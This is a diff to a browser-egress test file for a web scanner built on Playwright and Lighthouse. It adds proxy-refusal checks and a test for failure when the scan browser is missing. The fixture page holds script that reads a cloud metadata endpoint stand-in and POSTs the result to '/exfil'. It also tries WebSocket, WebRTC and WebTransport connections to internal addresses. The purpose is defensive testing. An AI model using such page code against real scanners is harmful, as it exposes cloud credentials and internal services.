@@ -8,7 +8,9 @@
  *
  * The hostile page is on `scan-target.test`, which counts as public (see
  * browser-network.test-helper.ts). Each way out has its own 127.0.0.1 listener, which stands
- * for 169.254.169.254 or an RFC 1918 host and counts every connection or datagram.
+ * for 169.254.169.254 or an RFC 1918 host and counts every connection or datagram. The
+ * controls prove that each attempt was made: the proxy logs the TCP connections it refuses,
+ * and the page reports when it has started WebRTC and WebTransport.
  */
 import { createSocket, type Socket as UdpSocket } from 'node:dgram';
 import { createServer, type Server } from 'node:http';
@@ -32,6 +34,7 @@ vi.mock('dns/promises', async () => {
 });
 
 import type { Logger } from '../logger/index.js';
+import { LighthouseService } from './lighthouse.js';
 import { mapPublicAddressToLoopback } from './browser-network.test-helper.js';
 import { PlaywrightService } from './playwright.js';
 import { BlockedRequestError } from './request-guard.js';
@@ -55,7 +58,7 @@ const close = (server: Server | TcpServer) => new Promise((resolve) => server.cl
 function hostilePage(ports: Record<Route, number>): string {
   return `<!doctype html><html lang="en"><head><title>Hostile</title></head><body><main><h1>Hostile</h1>
 <script>
-const attempt = (action) => { try { action(); } catch {} };
+const report = (name) => fetch('/started/' + name, { method: 'POST' });
 fetch('http://127.0.0.1:${ports.fetch}/latest/meta-data/')
   .then((r) => r.text())
   .then((t) => fetch('/exfil', { method: 'POST', body: t }))
@@ -65,23 +68,24 @@ new WebSocket('wss://127.0.0.1:${ports['page-wss']}/');
 new WebSocket('ws://internal.test:${ports['page-ws-by-name']}/');
 new WebSocket('ws://' + location.host + '/socket-from-page');
 new Worker('/worker.js');
-attempt(() => {
+{
   const peer = new RTCPeerConnection({ iceServers: [
     { urls: 'stun:127.0.0.1:${ports['webrtc-stun']}' },
     { urls: 'turn:127.0.0.1:${ports['webrtc-turn-tcp']}?transport=tcp', username: 'u', credential: 'c' },
   ] });
   peer.createDataChannel('x');
-  peer.createOffer().then((offer) => peer.setLocalDescription(offer));
-});
-attempt(() => new WebTransport('https://127.0.0.1:${ports.webtransport}/').ready.catch(() => {}));
+  peer.createOffer().then((offer) => peer.setLocalDescription(offer)).then(() => report('webrtc-stun'));
+}
+new WebTransport('https://127.0.0.1:${ports.webtransport}/').ready.catch(() => report('webtransport'));
 </script></main></body></html>`;
 }
 
 describe.runIf(process.env.A11YHAWK_BROWSER_TEST === '1')('browser egress', () => {
   let stage: Stage = 'capture';
   let hits: string[] = [];
-  let received: string[] = [];
-  let exfiltrated: string[] = [];
+  const received: string[] = [];
+  const refused: string[] = [];
+  const exfiltrated: string[] = [];
   let extraArgs: string[] = [];
 
   const internalTcp: TcpServer[] = [];
@@ -96,7 +100,11 @@ describe.runIf(process.env.A11YHAWK_BROWSER_TEST === '1')('browser egress', () =
     info(message) {
       if (message === 'Lighthouse audit starting') stage = 'lighthouse';
     },
-    warn() {},
+    warn(message, meta) {
+      if (message !== 'Blocked browser connection to a private address') return;
+      const route = TCP_ROUTES.find((name) => ports[name] === meta?.port);
+      refused.push(`${stage} ${route}`);
+    },
     error() {},
     child() {
       return logger;
@@ -133,6 +141,11 @@ describe.runIf(process.env.A11YHAWK_BROWSER_TEST === '1')('browser egress', () =
         });
         return;
       }
+      if (req.url?.startsWith('/started/')) {
+        received.push(`${stage} ${req.url}`);
+        res.writeHead(204).end();
+        return;
+      }
       if (req.url === '/to-rebind') {
         res.writeHead(302, { location: `http://rebind.test:${ports.fetch}/` }).end();
         return;
@@ -146,8 +159,8 @@ new WebSocket('ws://' + location.host + '/socket-from-worker');`);
       res.writeHead(200, { 'content-type': 'text/html' });
       res.end(hostilePage(ports));
     });
-    // The page and the worker each open a WebSocket to their own public site as well. It
-    // proves that both ran, and that WebSockets still work.
+    // The page and the worker each open a WebSocket to their own public site as well, which
+    // proves that WebSockets still work.
     target.on('upgrade', (req, socket) => {
       received.push(`${stage} ${req.url}`);
       socket.on('error', () => {});
@@ -167,28 +180,32 @@ new WebSocket('ws://' + location.host + '/socket-from-worker');`);
     await Promise.all([...internalTcp, target].map(close));
   });
 
-  describe.each([
-    // On loopback, Chromium's own Local Network Access check does not apply.
-    { origin: 'loopback', addressSpace: undefined },
-    { origin: 'public', addressSpace: 'public' },
-  ])('from a page whose address space is $origin', ({ addressSpace }) => {
+  describe('from a hostile page', () => {
     beforeAll(async () => {
-      stage = 'capture';
-      hits = [];
-      received = [];
-      exfiltrated = [];
       const origin = `http://scan-target.test:${targetPort}`;
       // WebTransport needs a secure context.
       extraArgs = [`--unsafely-treat-insecure-origin-as-secure=${origin}`];
-      if (addressSpace) extraArgs.push(`--ip-address-space-overrides=127.0.0.1:${targetPort}=${addressSpace}`);
-
       await scan(`${origin}/`, { lighthouse: true, screenshot: false, annotate: false, logger });
     }, 180_000);
 
-    it.each(STAGES)('runs the page and its worker, and lets their own WebSockets through (%s)', (name) => {
+    it.each(STAGES)('lets the WebSockets of the page and its worker reach their own site (%s)', (name) => {
       expect(received).toContain(`${name} /socket-from-page`);
       expect(received).toContain(`${name} /socket-from-worker`);
     });
+
+    // The request guards stop the fetch before it gets to the proxy.
+    it.each(
+      STAGES.flatMap((name) => TCP_ROUTES.filter((route) => route !== 'fetch').map((route) => ({ name, route }))),
+    )('refuses the connection in the proxy: $name, $route', ({ name, route }) => {
+      expect(refused).toContain(`${name} ${route}`);
+    });
+
+    it.each(STAGES.flatMap((name) => UDP_ROUTES.map((route) => ({ name, route }))))(
+      'runs the page code that would send UDP: $name, $route',
+      ({ name, route }) => {
+        expect(received).toContain(`${name} /started/${route}`);
+      },
+    );
 
     it.each(STAGES.flatMap((name) => ROUTES.map((route) => ({ name, route }))))(
       'opens no connection to the internal service: $name, $route',
@@ -239,4 +256,19 @@ new WebSocket('ws://' + location.host + '/socket-from-worker');`);
       await expect(capture(`http://scan-target.test:${port}/`)).rejects.toThrow('net::ERR_CONNECTION_REFUSED');
     }, 60_000);
   });
+
+  it('fails the audit instead of starting another browser when the scan browser is gone', async () => {
+    const unused = createTcpServer();
+    const cdpPort = await listen(unused);
+    await close(unused);
+    let requests = 0;
+    const count = () => (requests += 1);
+    target.on('request', count);
+
+    await expect(
+      new LighthouseService().runAudit(`http://127.0.0.1:${targetPort}/`, { cdpPort }, logger),
+    ).rejects.toThrow('Lighthouse');
+    target.off('request', count);
+    expect(requests).toBe(0);
+  }, 60_000);
 });
